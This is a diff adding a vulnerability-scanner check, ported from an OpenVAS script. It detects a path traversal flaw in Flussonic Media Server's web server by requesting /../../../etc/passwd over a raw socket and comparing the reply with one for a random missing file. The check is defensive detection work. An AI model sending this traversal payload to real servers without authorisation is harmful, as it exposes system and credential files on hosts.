@@ -1,0 +1,102 @@
+# Flussonic Media Server — path traversal file read in the embedded web server
+#
+# The embedded web server of Flussonic Media Server (Cowboy) resolves ../ sequences in the
+# request path, so any file of the host can be read without a login.
+#
+# Detection (QoD 75, read-only): GET / must answer with a "Server: Cowboy" header; then GET
+# /../../../etc/passwd (sent byte for byte over a raw socket, so the ../ sequences are not normalised) must
+# return a passwd line (root:...:0:0), while the same request for a random non-existent file returns none.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_flussonic_media_server_lfi_06_14.nasl (GPL-2.0-only).
+# Improvement over the NASL: a control request for a random missing file filters out servers that return the
+# same text for any request. The source only sends this request, the other flaws in the product advisory are
+# not covered.
+uid: 8f709207-5634-4f4f-a497-d4043dbb93b0
+name: "Flussonic Media Server path traversal file read"
+description: |
+  The embedded web server of Flussonic Media Server resolves ../ sequences in the request path, so a request
+  for /../../../etc/passwd returns local files without any login.
+
+  This check confirms a Cowboy server header on the web interface, then requests /../../../etc/passwd and
+  reports the issue when the reply holds a passwd line while a request for a random non-existent file holds
+  none. The request is sent over a raw socket so the ../ sequences reach the server unchanged. Nothing is
+  written to the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [flussonic, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2014/gb_flussonic_media_server_lfi_06_14.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      let m = "noctis" + rand_hex(6);
+      let get = |f| "GET /../../../" + f + " HTTP/1.0\r\nConnection: close\r\n\r\n";
+      #{ passwd_req: get.call("etc/passwd"), ctl_req: get.call("etc/" + m) }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {connected: false, banner: ""}
+
+  - id: init-passwd
+    action: set_var
+    var_name: passwd
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: gate
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: page
+
+  - id: read-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{sc.passwd_req}}"
+    timeout_secs: 10
+    condition: "page.connected && type_of(page.banner) == \"string\" && stridx(tolower(page.banner), \"server: cowboy\") >= 0"
+    store_as: passwd
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{sc.ctl_req}}"
+    timeout_secs: 10
+    condition: "page.connected && type_of(page.banner) == \"string\" && stridx(tolower(page.banner), \"server: cowboy\") >= 0"
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let txt = |r| if r.connected && type_of(r.banner) == "string" { r.banner } else { "" };
+      let hit = |b| ereg("root:.*:0:0", b);
+      #{ ok: stridx(tolower(txt.call(page)), "server: cowboy") >= 0 && ctl.connected && hit.call(txt.call(passwd)) && !hit.call(txt.call(ctl)) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Flussonic Media Server path traversal file read"
+        description: "A GET request with /../../../ followed by etc/passwd returned the content of the file, while a request for a random non-existent file returned nothing of the kind: any file of the server can be read without logging in."
+        remediation: "Upgrade Flussonic Media Server to a release that rejects ../ sequences in the request path and do not expose the web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /../../../etc/passwd returned passwd content; a random non-existent file did not"
+      stop: true
